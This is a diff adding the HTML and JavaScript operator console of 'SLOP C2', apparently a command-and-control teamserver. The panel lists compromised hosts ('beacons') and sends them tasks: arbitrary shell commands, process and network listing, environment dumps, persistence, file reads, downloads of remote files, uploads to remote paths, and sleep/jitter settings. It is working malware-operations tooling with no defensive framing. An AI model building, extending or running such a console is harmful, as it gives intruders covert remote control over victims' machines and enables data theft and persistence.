@@ -1,0 +1,381 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SLOP C2</title>
+<style>
+:root { --bg:#0d0a0b; --panel:#151012; --panel2:#1e1417; --border:#3a2429; --fg:#d7e0ee; --muted:#7f8ea8; --accent:#ff4d4d; --ok:#38d39f; --warn:#f5b942; --err:#ff5c72; --mono: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; }
+* { box-sizing:border-box; }
+body { margin:0; background:var(--bg); color:var(--fg); font:14px/1.45 system-ui, -apple-system, Segoe UI, sans-serif; }
+button, input, select { font:inherit; color:inherit; }
+button { background:var(--panel2); border:1px solid var(--border); border-radius:6px; padding:6px 10px; cursor:pointer; }
+button:hover { border-color:var(--accent); color:var(--accent); }
+button.primary { background:#3a1216; border-color:#7a2530; color:#ffd0d4; }
+button.danger { border-color:#7a2530; color:#ff9aa8; }
+input, select { background:#120d0f; border:1px solid var(--border); border-radius:6px; padding:6px 8px; }
+input:focus, select:focus { outline:none; border-color:var(--accent); }
+a { color:var(--accent); }
+.hidden { display:none !important; }
+#login { min-height:100vh; display:flex; align-items:center; justify-content:center; }
+.card { background:var(--panel); border:1px solid var(--border); border-radius:12px; padding:20px; }
+#login .card { width:340px; }
+#login h1 { margin:0 0 4px; font-size:26px; letter-spacing:1px; font-family:'Creepster','Nosifer',cursive; font-weight:400; }
+.sub { color:var(--muted); font-size:12px; margin-bottom:16px; }
+.field { display:flex; flex-direction:column; gap:4px; margin-bottom:10px; }
+.field label { color:var(--muted); font-size:12px; }
+.err { color:var(--err); font-size:12px; min-height:16px; margin-top:6px; }
+header { display:flex; align-items:center; gap:14px; padding:10px 16px; background:var(--panel); border-bottom:1px solid var(--border); }
+header h1 { font-size:20px; margin:0; letter-spacing:1px; font-family:'Creepster','Nosifer',cursive; font-weight:400; }
+header .spacer { flex:1; }
+.pill { font-size:12px; padding:2px 8px; border-radius:999px; border:1px solid var(--border); color:var(--muted); }
+.pill.ok { color:var(--ok); border-color:#1f5c47; }
+.pill.off { color:var(--err); border-color:#5c2730; }
+main { display:grid; grid-template-columns: 540px 1fr; grid-template-rows: 1fr 220px; gap:10px; padding:10px; height:calc(100vh - 49px); }
+.panel { background:var(--panel); border:1px solid var(--border); border-radius:10px; display:flex; flex-direction:column; min-height:0; overflow:hidden; }
+.panel h2 { margin:0; padding:9px 12px; font-size:12px; text-transform:uppercase; letter-spacing:1px; color:var(--muted); border-bottom:1px solid var(--border); display:flex; gap:8px; align-items:center; }
+.panel .body { padding:10px 12px; overflow:auto; flex:1; min-height:0; }
+#beacons { grid-row:1 / span 2; }
+table { width:100%; border-collapse:collapse; }
+th, td { text-align:left; padding:6px 6px; border-bottom:1px solid #1a2333; font-size:12px; }
+th { color:var(--muted); font-weight:600; position:sticky; top:0; background:var(--panel); }
+tr.brow { cursor:pointer; }
+tr.brow:hover { background:#241419; }
+tr.brow.sel { background:#2a161a; }
+td.mono, .mono { font-family:var(--mono); font-size:11.5px; }
+td.host { max-width:170px; overflow:hidden; text-overflow:ellipsis; white-space:nowrap; }
+td.addr { max-width:135px; overflow:hidden; text-overflow:ellipsis; white-space:nowrap; }
+td.state { white-space:nowrap; }
+.dot { display:inline-block; width:8px; height:8px; border-radius:50%; margin-right:5px; }
+.dot.on { background:var(--ok); box-shadow:0 0 6px var(--ok); }
+.dot.off { background:#5a667a; }
+.actions { display:flex; flex-wrap:wrap; gap:6px; margin-bottom:10px; }
+.row { display:flex; gap:6px; align-items:center; margin-bottom:8px; }
+.row input[type=text] { flex:1; }
+#console { font-family:var(--mono); font-size:12px; white-space:pre-wrap; word-break:break-word; background:#0d090a; border:1px solid var(--border); border-radius:6px; padding:10px; min-height:120px; max-height:300px; overflow:auto; }
+#events { grid-column:2; }
+.ev { font-family:var(--mono); font-size:11.5px; padding:2px 0; border-bottom:1px solid #151d2b; white-space:pre-wrap; }
+.ev .t { color:var(--muted); }
+.ev.checkin { color:var(--ok); }
+.ev.offline { color:var(--err); }
+.ev.task { color:var(--accent); }
+.ev.result { color:#ff9aa8; }
+.ev.operator { color:var(--warn); }
+.badge { font-size:10px; padding:1px 5px; border-radius:4px; background:#1b2638; color:var(--muted); }
+.muted { color:var(--muted); }
+@media (max-width: 900px) { main { grid-template-columns: 1fr; grid-template-rows: auto 1fr 180px; height:auto; } #beacons { grid-row:auto; max-height:300px; } #events { grid-column:1; } }
+</style>
+</head>
+<body>
+
+<div id="login">
+  <form class="card" id="loginForm">
+    <h1>SLOP C2</h1>
+    <div class="sub">KCP/UDP teamserver · operator console</div>
+    <div class="field"><label>Operator</label><input id="user" type="text" autocomplete="username" value="alpha" required></div>
+    <div class="field"><label>Password</label><input id="pass" type="password" autocomplete="current-password" required></div>
+    <button class="primary" type="submit" style="width:100%">Connect</button>
+    <div class="err" id="loginErr"></div>
+  </form>
+</div>
+
+<div id="app" class="hidden">
+  <header>
+    <h1>SLOP C2</h1>
+    <span class="pill" id="who"></span>
+    <span class="pill ok" id="connState">live</span>
+    <span class="spacer"></span>
+    <span class="pill" id="beaconCount">0 beacons</span>
+    <button id="refreshBtn">Refresh</button>
+    <button id="logoutBtn" class="danger">Logout</button>
+  </header>
+  <main>
+    <section class="panel" id="beacons">
+      <h2>Beacons <span class="badge" id="bcountBadge">0</span></h2>
+      <div class="body" style="padding:0">
+        <table>
+          <thead><tr><th>ID</th><th>Host</th><th>User</th><th>Addr</th><th>State</th></tr></thead>
+          <tbody id="beaconRows"></tbody>
+        </table>
+      </div>
+    </section>
+
+    <section class="panel" id="work">
+      <h2>Session <span class="badge mono" id="selId">none</span></h2>
+      <div class="body">
+        <div class="actions">
+          <button data-op="sysinfo">sysinfo</button>
+          <button data-op="ps">ps</button>
+          <button data-op="netstat">netstat</button>
+          <button data-op="env">env</button>
+          <button data-op="persist">persist</button>
+          <button data-op="exit" class="danger">exit beacon</button>
+        </div>
+        <div class="row">
+          <span class="muted mono">$</span>
+          <input id="execCmd" type="text" placeholder="shell command (exec)..." autocomplete="off">
+          <button class="primary" id="execBtn">Run</button>
+        </div>
+        <div class="row">
+          <input id="lsPath" type="text" placeholder="path for ls/cat (default .)" value=".">
+          <button id="lsBtn">ls</button>
+          <button id="catBtn">cat</button>
+        </div>
+        <div class="row">
+          <input id="dlPath" type="text" placeholder="remote path to download">
+          <button id="dlBtn">download</button>
+        </div>
+        <div class="row">
+          <input id="upFile" type="file">
+          <input id="upPath" type="text" placeholder="remote path for upload" style="max-width:220px">
+          <button id="upBtn">upload</button>
+        </div>
+        <div class="row">
+          <input id="sleepMs" type="text" placeholder="sleep ms" value="5000" style="max-width:110px">
+          <input id="sleepJit" type="text" placeholder="jitter %" value="20" style="max-width:90px">
+          <button id="sleepBtn">set sleep</button>
+          <span class="spacer" style="flex:1"></span>
+          <span class="muted mono" id="taskState"></span>
+        </div>
+        <div id="console" class="muted">select a beacon and run a task</div>
+      </div>
+    </section>
+
+    <section class="panel" id="events">
+      <h2>Events <span class="badge" id="evCount">0</span></h2>
+      <div class="body" id="eventList"></div>
+    </section>
+  </main>
+</div>
+
+<script>
+const $ = (id) => document.getElementById(id);
+let token = sessionStorage.getItem('c2token') || '';
+let user = sessionStorage.getItem('c2user') || '';
+let selected = '';
+let beacons = [];
+let lastEventsKey = '';
+let pollTimer = null;
+
+function b64encBytes(u8) {
+  let s = '';
+  const chunk = 0x8000;
+  for (let i = 0; i < u8.length; i += chunk) s += String.fromCharCode.apply(null, u8.subarray(i, i + chunk));
+  return btoa(s);
+}
+function b64encStr(s) { return b64encBytes(new TextEncoder().encode(s)); }
+function b64decBytes(b64) {
+  const bin = atob(b64 || '');
+  const out = new Uint8Array(bin.length);
+  for (let i = 0; i < bin.length; i++) out[i] = bin.charCodeAt(i);
+  return out;
+}
+function b64decStr(b64) {
+  try { return new TextDecoder('utf-8', { fatal: false }).decode(b64decBytes(b64)); } catch { return ''; }
+}
+function esc(s) { return String(s ?? '').replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c])); }
+
+async function api(path, opts = {}) {
+  const r = await fetch(path, { cache: 'no-store', ...opts });
+  let j = null;
+  try { j = await r.json(); } catch {}
+  if (!r.ok) throw new Error((j && j.error) || ('http ' + r.status));
+  return j;
+}
+
+function showLogin() {
+  $('login').classList.remove('hidden');
+  $('app').classList.add('hidden');
+  stopPoll();
+}
+function showApp() {
+  $('login').classList.add('hidden');
+  $('app').classList.remove('hidden');
+  $('who').textContent = user;
+  refreshAll();
+  startPoll();
+}
+
+$('loginForm').onsubmit = async (e) => {
+  e.preventDefault();
+  $('loginErr').textContent = '';
+  const u = $('user').value.trim(), p = $('pass').value;
+  try {
+    const j = await api('/api/login', { method: 'POST', headers: {'Content-Type':'application/json'}, body: JSON.stringify({user:u, pass:p}) });
+    token = j.token; user = j.user;
+    sessionStorage.setItem('c2token', token); sessionStorage.setItem('c2user', user);
+    showApp();
+  } catch (err) { $('loginErr').textContent = err.message; }
+};
+
+$('logoutBtn').onclick = async () => {
+  try { await api('/api/logout?token=' + encodeURIComponent(token), { method:'POST' }); } catch {}
+  token = ''; user = '';
+  sessionStorage.removeItem('c2token'); sessionStorage.removeItem('c2user');
+  showLogin();
+};
+
+function logConsole(text, cls) {
+  const c = $('console');
+  if (c.classList.contains('muted')) { c.textContent = ''; c.classList.remove('muted'); }
+  const d = document.createElement('div');
+  if (cls) d.style.color = cls;
+  d.textContent = text;
+  c.appendChild(d);
+  c.scrollTop = c.scrollHeight;
+}
+function setConsole(text) {
+  const c = $('console');
+  c.textContent = text;
+  c.classList.remove('muted');
+}
+
+async function refreshBeacons() {
+  const j = await api('/api/beacons?token=' + encodeURIComponent(token));
+  beacons = j.beacons || [];
+  $('beaconCount').textContent = beacons.length + ' beacons';
+  $('bcountBadge').textContent = beacons.length;
+  const tb = $('beaconRows');
+  tb.innerHTML = '';
+  for (const b of beacons) {
+    const tr = document.createElement('tr');
+    tr.className = 'brow' + (b.id === selected ? ' sel' : '');
+    tr.innerHTML = `<td class="mono" title="${esc(b.id)}">${esc(b.id.slice(-6))}</td>
+      <td class="host" title="${esc(b.hostname)} ${esc(b.os)}/${esc(b.arch)}">${esc(b.hostname)}<div class="muted" style="font-size:10px">${esc(b.os)}/${esc(b.arch)}</div></td>
+      <td>${esc(b.username)}</td>
+      <td class="mono addr" title="${esc(b.addr)}">${esc(b.addr)}</td>
+      <td class="state"><span class="dot ${b.online ? 'on' : 'off'}"></span>${b.online ? 'on' : 'off'} <span class="badge">${b.sleep_ms}ms</span></td>`;
+    tr.onclick = () => selectBeacon(b.id);
+    tb.appendChild(tr);
+  }
+  if (!selected && beacons.length) selectBeacon((beacons.find(b => b.online) || beacons[0]).id);
+  if (selected && !beacons.some(b => b.id === selected)) selected = '';
+  $('selId').textContent = selected || 'none';
+}
+
+function selectBeacon(id) {
+  selected = id;
+  $('selId').textContent = id;
+  const b = beacons.find(x => x.id === id);
+  if (b) setConsole(`selected ${b.hostname} (${b.username}) ${b.os}/${b.arch} @ ${b.addr}\nid: ${b.id}\nsleep: ${b.sleep_ms}ms jitter: ${b.jitter}%`);
+  refreshBeacons().catch(()=>{});
+}
+
+async function refreshEvents() {
+  const j = await api('/api/events?token=' + encodeURIComponent(token));
+  const evs = j.events || [];
+  const key = evs.join('\n');
+  if (key === lastEventsKey) return;
+  lastEventsKey = key;
+  $('evCount').textContent = evs.length;
+  const box = $('eventList');
+  box.innerHTML = '';
+  for (const e of evs.slice(-120)) {
+    const cls = e.startsWith('checkin') ? 'checkin' : e.startsWith('offline') ? 'offline' : e.startsWith('task ') ? 'task' : e.startsWith('result') ? 'result' : e.startsWith('operator') ? 'operator' : '';
+    const d = document.createElement('div');
+    d.className = 'ev ' + cls;
+    d.textContent = e;
+    box.appendChild(d);
+  }
+  box.scrollTop = box.scrollHeight;
+}
+
+async function refreshAll() {
+  try {
+    await refreshBeacons();
+    await refreshEvents();
+    $('connState').textContent = 'live'; $('connState').className = 'pill ok';
+  } catch (e) {
+    $('connState').textContent = 'error: ' + e.message; $('connState').className = 'pill off';
+  }
+}
+function startPoll() { stopPoll(); pollTimer = setInterval(refreshAll, 1500); }
+function stopPoll() { if (pollTimer) clearInterval(pollTimer); pollTimer = null; }
+
+async function createTask(op, arg1, arg2, label) {
+  if (!selected) { logConsole('no beacon selected', '#ff5c72'); return null; }
+  $('taskState').textContent = 'queuing...';
+  try {
+    const j = await api('/api/task', { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify({ token, beacon: selected, op, arg1: b64encStr(arg1 || ''), arg2: arg2 || '' }) });
+    const tid = j.task_id;
+    $('taskState').textContent = `task ${tid} (${label || op}) running...`;
+    logConsole(`[task ${tid}] ${label || op}`, '#7f8ea8');
+    return tid;
+  } catch (e) { $('taskState').textContent = 'error'; logConsole('task error: ' + e.message, '#ff5c72'); return null; }
+}
+
+async function waitTask(tid, opts = {}) {
+  for (let i = 0; i < 600; i++) {
+    const j = await api('/api/result?token=' + encodeURIComponent(token) + '&id=' + encodeURIComponent(tid));
+    if (Number(j.state) === 2) {
+      $('taskState').textContent = `task ${tid} done (status ${j.status})`;
+      if (j.status !== 0) {
+        logConsole('[' + (j.status ? 'error' : 'ok') + '] ' + b64decStr(j.output_b64), '#ff9aa8');
+      } else if (opts.binary) {
+        return j.output_b64;
+      } else {
+        logConsole(b64decStr(j.output_b64) || '(no output)');
+      }
+      return j.output_b64;
+    }
+    await new Promise(r => setTimeout(r, 250));
+  }
+  $('taskState').textContent = `task ${tid} timeout`;
+  logConsole('task timed out', '#ff5c72');
+  return null;
+}
+
+async function runTask(op, arg1, arg2, label) {
+  const tid = await createTask(op, arg1, arg2, label);
+  if (tid) await waitTask(tid);
+}
+
+$('execBtn').onclick = () => {
+  const cmd = $('execCmd').value.trim();
+  if (!cmd) return;
+  runTask('exec', cmd, '', cmd);
+  $('execCmd').value = '';
+};
+$('execCmd').onkeydown = (e) => { if (e.key === 'Enter') $('execBtn').click(); };
+$('lsBtn').onclick = () => runTask('ls', $('lsPath').value.trim() || '.', '', 'ls');
+$('catBtn').onclick = () => runTask('cat', $('lsPath').value.trim() || '.', '', 'cat');
+$('sleepBtn').onclick = () => runTask('sleep', $('sleepMs').value.trim(), $('sleepJit').value.trim(), 'sleep');
+document.querySelectorAll('[data-op]').forEach(b => b.onclick = () => runTask(b.dataset.op, '', '', b.dataset.op));
+
+$('dlBtn').onclick = async () => {
+  const p = $('dlPath').value.trim();
+  if (!p) return;
+  const tid = await createTask('download', p, '', 'download ' + p);
+  if (!tid) return;
+  const b64 = await waitTask(tid, { binary: true });
+  if (!b64) return;
+  const bytes = b64decBytes(b64);
+  const blob = new Blob([bytes], { type: 'application/octet-stream' });
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(blob);
+  a.download = p.split('/').pop() || 'download.bin';
+  a.click();
+  setTimeout(() => URL.revokeObjectURL(a.href), 5000);
+  logConsole(`[download] saved ${bytes.length} bytes as ${a.download}`, '#38d39f');
+};
+
+$('upBtn').onclick = async () => {
+  const f = $('upFile').files[0];
+  const remote = $('upPath').value.trim();
+  if (!f || !remote) { logConsole('choose a local file and remote path', '#ff5c72'); return; }
+  const buf = new Uint8Array(await f.arrayBuffer());
+  if (buf.length > 300000) { logConsole('file too large for single KCP message (>300000 bytes)', '#ff5c72'); return; }
+  await runTask('upload', remote, b64encBytes(buf), 'upload ' + f.name + ' -> ' + remote);
+};
+
+$('refreshBtn').onclick = () => refreshAll();
+$('logoutBtn').onclick = $('logoutBtn').onclick;
+
+(async () => {
+  if (token && user) {
+    try { await refreshBeacons(); showApp(); } catch { token=''; user=''; showLogin(); }
+  } else showLogin();
+})();
+</script>
+</body>
+</html>
